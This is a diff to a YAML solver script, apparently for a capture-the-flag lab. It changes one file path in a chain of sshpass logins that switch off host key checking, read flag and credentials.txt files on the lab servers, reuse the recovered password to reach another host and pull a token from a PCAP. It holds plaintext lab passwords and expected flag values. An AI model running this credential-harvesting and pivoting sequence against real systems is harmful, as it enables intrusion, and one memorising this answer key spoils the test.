@@ -30,7 +30,7 @@ solver:
     command: sshpass -p 'T1t4n_0ps_2024#' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null operator@{target.server-charlie} 'find /root -name flag.txt -exec cat {} \;' 2>&1
     expect: b0x
   - name: Read analyst credentials from server-charlie
-    command: sshpass -p 'T1t4n_0ps_2024#' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null operator@{target.server-charlie} 'find /opt/titan -name credentials.txt -exec cat {} \;' 2>&1 | grep -o 'T1t4n_4n4lyst#'
+    command: sshpass -p 'T1t4n_0ps_2024#' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null operator@{target.server-charlie} 'find /opt/trailline -name credentials.txt -exec cat {} \;' 2>&1 | grep -o 'T1t4n_4n4lyst#'
     expect: T1t4n_4n4lyst#
   - name: SSH to server-delta and extract token 4 from PCAP
     command: sshpass -p 'T1t4n_4n4lyst#' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null analyst@{target.server-delta} 'strings /home/analyst/evidence/traffic.pcap | grep -o "token=pwn" | head -1 | sed "s/token=//"' 2>&1
